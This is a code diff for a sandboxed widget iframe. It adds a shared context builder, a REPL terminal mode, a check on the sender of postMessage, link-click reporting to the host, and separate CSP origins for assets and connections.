+  geocode: (q) => request('mapGeocode', { q: q }),
+  reverseGeocode: (lat, lng) => request('mapGeocode', { lat: lat, lng: lng })
 };
 function hasWidgetExport(body){ return /export\\s+(?:async\\s+)?function\\s+render\\b|export\\s+(?:const|let|var)\\s+render\\b|export\\s*\\{[^}]*\\brender\\b[^}]*\\}/.test(body); }
 function hasLinkExport(body){ return /export\\s+(?:async\\s+)?function\\s+connect\\b|export\\s+(?:const|let|var)\\s+connect\\b|export\\s*\\{[^}]*\\bconnect\\b[^}]*\\}/.test(body); }
@@ -793,6 +1171,16 @@ function cleanModuleCode(raw, mode){
   }
   return code;
 }
+// The ONE ctx literal. Extracted so mode:'repl' (below) hands the Terminal the
+// exact object a widget gets — if the two were built separately they would drift,
+// and contractDrift.test.ts only checks that this document MENTIONS each method,
+// so a repl-only omission would pass unnoticed.
+function buildWidgetCtx(user){
+  const root = document.getElementById('root');
+  const onThemeChange = (cb) => { if (typeof cb === 'function') themeCbs.push(cb); return () => { const i = themeCbs.indexOf(cb); if (i >= 0) themeCbs.splice(i, 1); }; };
+  const onResume = (cb) => { if (typeof cb === 'function') resumeCbs.push(cb); return () => { const i = resumeCbs.indexOf(cb); if (i >= 0) resumeCbs.splice(i, 1); }; };
+  return { mount: root, data, embed, store, theme: currentTheme, onThemeChange, onResume, state: widgetState, setState, emit: busEmit, on: busOn, onCleanup: (fn) => cleanups.push(fn), image: ctxImage, video: ctxVideo, audio: ctxAudio, map, user: (user && typeof user === 'object') ? user : null, usage, room, wallet };
+}
 async function boot(code, theme, mode, state, user){
   cleanups.forEach(fn => { try{ fn(); }catch(e){} }); cleanups = [];
   busHandlers.clear(); linkHandlers.A.clear(); linkHandlers.B.clear();
@@ -803,6 +1191,16 @@ async function boot(code, theme, mode, state, user){
   themeCbs = []; resumeCbs = []; setTheme(theme);
   widgetState = (state && typeof state === 'object') ? state : {};
   const root = document.getElementById('root'); root.innerHTML='';
+  // Terminal mode (the Logs tab). Build the SAME ctx a widget gets, publish it
+  // for the REPL, and stop: no cleanModuleCode, no data: URL, no import(), no
+  // render(). This frame exists so ctx.data.history(...) can be typed by hand,
+  // and it must never become a second live instance of the widget — that would
+  // double every subscription, re-run every side effect, and race the real
+  // frame's ctx.store/ctx.setState writes.
+  //
+  // ctx.mount stays the real (empty) #root rather than null, so a pasted widget
+  // snippet doing ctx.mount.appendChild / getBoundingClientRect() still works.
+  if (mode === 'repl') { armRepl(buildWidgetCtx(user)); return; }
   try {
     // data: URL module import — works inside an opaque-origin sandboxed iframe
     // (blob: URLs are unreliable there). The module may still import() CDN libs.
@@ -819,16 +1217,26 @@ async function boot(code, theme, mode, state, user){
       await mod.connect(ctx);
     } else {
       if (typeof mod.render !== 'function') throw new Error('Widget module has no render() export');
-      const onThemeChange = (cb) => { if (typeof cb === 'function') themeCbs.push(cb); return () => { const i = themeCbs.indexOf(cb); if (i >= 0) themeCbs.splice(i, 1); }; };
-      const onResume = (cb) => { if (typeof cb === 'function') resumeCbs.push(cb); return () => { const i = resumeCbs.indexOf(cb); if (i >= 0) resumeCbs.splice(i, 1); }; };
-      const ctx = { mount: root, data, embed, store, theme: currentTheme, onThemeChange, onResume, state: widgetState, setState, emit: busEmit, on: busOn, onCleanup: (fn) => cleanups.push(fn), image: ctxImage, video: ctxVideo, map, user: (user && typeof user === 'object') ? user : null, usage, room, wallet };
-      await mod.render(ctx);
+      await mod.render(buildWidgetCtx(user));
     }
   } catch(err){ showError(err); }
+  // A widget/link frame is NOT a terminal. Settling replArmed with null makes an
+  // eval:request sent here answer with an error instead of hanging until the
+  // host's timeout.
+  finally { armRepl(null); }
 }
 window.addEventListener('message', (e) => {
+  // Only the HOST may drive this document. Without this, any nested browsing
+  // context the widget creates — an iframe it appends, a frame a CDN library
+  // opens — could postMessage up and forge an 'init' (booting arbitrary code
+  // into this frame), a 'data:response' (spoofing an account or market result
+  // the widget then trusts and trades on), or an 'eval:request'. Comparing
+  // WindowProxy identities is allowed cross-origin; it reads no properties.
+  // It also rejects a MessageEvent synthesized inside this document (source null).
+  if (e.source !== parent) return;
   const m = e.data; if(!m || m.__nexow !== true) return;
   if (m.type === 'init') { appOrigin = typeof m.appOrigin === 'string' ? m.appOrigin : ''; boot(m.code, m.theme, m.mode, m.state, m.user); }
+  else if (m.type === 'eval:request'){ runEval(m.reqId, m.source); }
   else if (m.type === 'capture:request'){ capture(m.reqId, m.opts); }
   else if (m.type === 'theme:update'){ setTheme(m.theme); themeCbs.forEach(cb => { try{ cb(currentTheme); }catch(e){ console.error(e); } }); }
   else if (m.type === 'data:pause'){ setRafPaused(true); }
@@ -858,6 +1266,65 @@ window.addEventListener('contextmenu', (e) => {
   e.preventDefault();
   parent.postMessage({ __nexow:true, type:'contextmenu', x: e.clientX, y: e.clientY }, '*');
 });
+// A link inside a widget cannot navigate anywhere useful: the sandbox is
+// allow-scripts only, so target="_blank" is silently swallowed by the browser, a
+// plain external href REPLACES this document (and the bridge goes silent), and a
+// relative href resolves against the APP origin and hits X-Frame-Options: DENY.
+// All three read to the user as "the link is broken". Report the click up instead
+// and let the host decide what it means.
+//
+// BUBBLE phase, and we bail on defaultPrevented: a widget that owns its own
+// <a href="#" onclick> tabs has already called preventDefault by the time we run,
+// so it keeps working untouched — and that is also the documented opt-out, next to
+// the explicit data-nexow-no-embed attribute. A capture-phase listener would break
+// all of it. We never stopPropagation, so the widget's own delegated handlers
+// still see every event.
+//
+// getAttribute('href'), NOT a.href: the IDL property has already been resolved by
+// the browser against the srcdoc's inherited base (the app origin), which destroys
+// exactly the distinction the host needs — "/alice" (an in-app profile route the
+// codegen prompt asks for) versus a real external site.
+function nexowSiteLinkAt(e){
+  if (e.defaultPrevented || !e.isTrusted) return null;
+  const sel = window.getSelection && window.getSelection();
+  if (sel && !sel.isCollapsed) return null; // a text drag fires a click on mouseup
+  const path = typeof e.composedPath === 'function' ? e.composedPath() : [];
+  const node = path[0] || e.target;
+  const a = node && node.closest ? node.closest('a[href], area[href]') : null;
+  if (!a || a.hasAttribute('data-nexow-no-embed')) return null;
+  const raw = (a.getAttribute('href') || '').trim();
+  if (!raw || raw.charAt(0) === '#') return null;
+  if (/^(javascript|data|blob|about|file|vbscript):/i.test(raw)) return null;
+  return { a: a, raw: raw };
+}
+function nexowReportSiteOpen(e){
+  if (e.button !== 0 && e.button !== 1) return;
+  const hit = nexowSiteLinkAt(e);
+  if (!hit) return;
+  e.preventDefault();
+  // The link's full rect, clamped to this iframe's viewport, so the host can morph
+  // a card out of the actual link — and so a full-bleed or wrapped anchor can't
+  // produce a flyer the size of the whole widget.
+  const r = hit.a.getBoundingClientRect();
+  const vw = document.documentElement.clientWidth || 0;
+  const vh = document.documentElement.clientHeight || 0;
+  const x = Math.max(0, r.left), y = Math.max(0, r.top);
+  parent.postMessage({ __nexow:true, type:'site:open',
+    href: hit.raw,
+    text: (hit.a.textContent || '').trim().slice(0, 80),
+    x: x, y: y,
+    w: Math.max(8, Math.min(r.width, vw - x)),
+    h: Math.max(8, Math.min(r.height, vh - y)),
+    // Cmd/Ctrl/Shift or middle-click is the escape hatch — the host opens a real
+    // browser tab instead of a widget. These modifiers do nothing at all today.
+    // data-nexow-open="tab" asks for the same outcome explicitly: a widget cannot
+    // window.open (no allow-popups), so this is the only way its own markup can
+    // offer a working "open the real site" button.
+    alt: e.button === 1 || !!(e.metaKey || e.ctrlKey || e.shiftKey)
+      || hit.a.getAttribute('data-nexow-open') === 'tab' }, '*');
+}
+window.addEventListener('click', nexowReportSiteOpen);
+window.addEventListener('auxclick', nexowReportSiteOpen);
 parent.postMessage({ __nexow:true, type:'ready' }, '*');
 <\/script></body></html>`
 
@@ -866,29 +1333,35 @@ parent.postMessage({ __nexow:true, type:'ready' }, '*');
 let _appSrcdoc: string | null = null
 
 /**
- * The sandbox document with the app's own origin(s) allowed in BOTH img-src and
- * media-src:
+ * The sandbox document with the app's own origin(s) allowed in img-src, media-src
+ * and connect-src:
  * - the Supabase storage origin, so a dropped-image widget (imageWidgetCode) can
- *   display the file it just uploaded there;
- * - the app's own origin, so ctx.image(url)/ctx.video(url) — which route through
- *   /api/connections/image and /api/connections/video on THIS origin — actually
- *   load. window is guarded because this module is also imported by unit tests
- *   with no DOM.
+ *   display the file it just uploaded there. ASSETS ONLY — it is deliberately kept
+ *   out of connect-src (see sandboxCsp).
+ * - the app's own origin, so ctx.image(url)/ctx.video(url)/ctx.map.tileUrl() — which
+ *   route through /api/connections/image, /api/connections/video and /api/maps/tile
+ *   on THIS origin — both DISPLAY and can be read back by a library (a WebGL texture,
+ *   a canvas composite, html-to-image's inliner). window is guarded because this
+ *   module is also imported by unit tests with no DOM.
  * Falls back to the static SANDBOX_SRCDOC when neither is reachable.
  */
 export function sandboxSrcdoc(): string {
   if (_appSrcdoc) return _appSrcdoc
-  let extra = ''
+  let assets = ''
+  let connect = ''
   try {
     // Lazy + guarded: this module is imported by unit tests with no Nuxt app.
     const url = (useRuntimeConfig().public as { supabase?: { url?: string } }).supabase?.url
-    if (typeof url === 'string' && url) extra += ` ${new URL(url).origin}`
+    if (typeof url === 'string' && url) assets += ` ${new URL(url).origin}`
   } catch {
     // Outside a Nuxt app context — the static doc is the right answer there.
   }
   if (typeof window !== 'undefined' && window.location?.origin) {
-    extra += ` ${window.location.origin}`
+    assets += ` ${window.location.origin}`
+    connect += ` ${window.location.origin}`
   }
-  _appSrcdoc = extra ? SANDBOX_SRCDOC.replace(SANDBOX_CSP, sandboxCsp(extra)) : SANDBOX_SRCDOC
+  _appSrcdoc = assets || connect
+    ? SANDBOX_SRCDOC.replace(SANDBOX_CSP, sandboxCsp(assets, connect))
+    : SANDBOX_SRCDOC
   return _appSrcdoc
 }
